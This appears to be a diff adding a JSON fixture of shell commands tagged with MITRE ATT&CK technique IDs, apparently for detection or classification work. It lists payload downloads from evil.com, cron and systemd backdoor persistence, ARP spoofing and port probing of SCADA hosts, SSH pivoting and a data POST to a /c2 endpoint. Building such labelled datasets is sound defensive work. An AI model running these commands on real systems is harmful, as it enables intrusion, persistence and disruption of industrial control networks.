@@ -1,0 +1,162 @@
+[
+  {
+    "command": "wget http://evil.com/payload.sh",
+    "technique_id": "T1105",
+    "context": {
+      "cwd": "/tmp",
+      "user": "www-data"
+    }
+  },
+  {
+    "command": "curl -o /tmp/payload.sh http://evil.com/payload.sh",
+    "technique_id": "T1105",
+    "context": {
+      "cwd": "/tmp",
+      "user": "www-data"
+    }
+  },
+  {
+    "command": "echo '* * * * * /tmp/payload.sh' | crontab -",
+    "technique_id": "T1053.003",
+    "context": {
+      "cwd": "/etc",
+      "user": "root"
+    }
+  },
+  {
+    "command": "echo 'bash /tmp/payload.sh' > /etc/cron.d/update",
+    "technique_id": "T1053.003",
+    "context": {
+      "cwd": "/etc/cron.d",
+      "user": "root"
+    }
+  },
+  {
+    "command": "chmod +x /tmp/payload.sh",
+    "technique_id": "T1222",
+    "context": {
+      "cwd": "/tmp",
+      "user": "www-data"
+    }
+  },
+  {
+    "command": "chmod 777 /var/www/html/index.php",
+    "technique_id": "T1222",
+    "context": {
+      "cwd": "/var/www/html",
+      "user": "www-data"
+    }
+  },
+  {
+    "command": "systemctl enable backdoor.service && systemctl start backdoor.service",
+    "technique_id": "T1543.002",
+    "context": {
+      "cwd": "/etc/systemd/system",
+      "user": "root"
+    }
+  },
+  {
+    "command": "cat > /etc/systemd/system/backdoor.service << 'EOF'\n[Service]\nExecStart=/tmp/payload.sh\nEOF",
+    "technique_id": "T1543.002",
+    "context": {
+      "cwd": "/etc/systemd/system",
+      "user": "root"
+    }
+  },
+  {
+    "command": "python3 -c 'import urllib.request; urllib.request.urlretrieve(\"http://evil.com/payload.sh\", \"/tmp/payload.sh\")'",
+    "technique_id": "T1105",
+    "context": {
+      "cwd": "/tmp",
+      "user": "www-data"
+    }
+  },
+  {
+    "command": "scp user@192.168.1.100:/home/user/payload.sh /tmp/payload.sh",
+    "technique_id": "T1105",
+    "context": {
+      "cwd": "/tmp",
+      "user": "root"
+    }
+  },
+  {
+    "command": "arpspoof -i eth0 -t 192.168.100.10 192.168.100.1",
+    "technique_id": "T0830",
+    "context": {
+      "cwd": "/opt/scada",
+      "user": "operator"
+    }
+  },
+  {
+    "command": "ettercap -T -q -M arp:remote /192.168.100.10// /192.168.100.1//",
+    "technique_id": "T0830",
+    "context": {
+      "cwd": "/opt/scada",
+      "user": "operator"
+    }
+  },
+  {
+    "command": "ssh operator@192.168.100.50 -p 22",
+    "technique_id": "T0859",
+    "context": {
+      "cwd": "/home/operator",
+      "user": "operator"
+    }
+  },
+  {
+    "command": "nc -zv 192.168.100.10 502",
+    "technique_id": "T0885",
+    "context": {
+      "cwd": "/opt/scada",
+      "user": "operator"
+    }
+  },
+  {
+    "command": "nmap -p 102 192.168.100.10",
+    "technique_id": "T0885",
+    "context": {
+      "cwd": "/opt/scada",
+      "user": "operator"
+    }
+  },
+  {
+    "command": "ssh -D 1080 operator@192.168.100.1",
+    "technique_id": "T0886",
+    "context": {
+      "cwd": "/home/operator",
+      "user": "operator"
+    }
+  },
+  {
+    "command": "proxychains nmap -sT 192.168.100.0/24",
+    "technique_id": "T0886",
+    "context": {
+      "cwd": "/opt/scada",
+      "user": "operator"
+    }
+  },
+  {
+    "command": "wget http://evil.com/payload.sh -O /etc/cron.d/update",
+    "technique_id": "T1053.003",
+    "context": {
+      "cwd": "/etc/cron.d",
+      "user": "root"
+    }
+  },
+  {
+    "command": "wget http://evil.com/firmware.bin -O /etc/init.d/update",
+    "technique_id": "T1543.002",
+    "context": {
+      "cwd": "/etc/init.d",
+      "user": "root"
+    }
+  },
+  {
+    "command": "curl -X POST -d 'data=exfil' http://192.168.1.100/c2",
+    "technique_id": "T1071.001",
+    "context": {
+      "cwd": "/tmp",
+      "user": "www-data"
+    }
+  }
+]
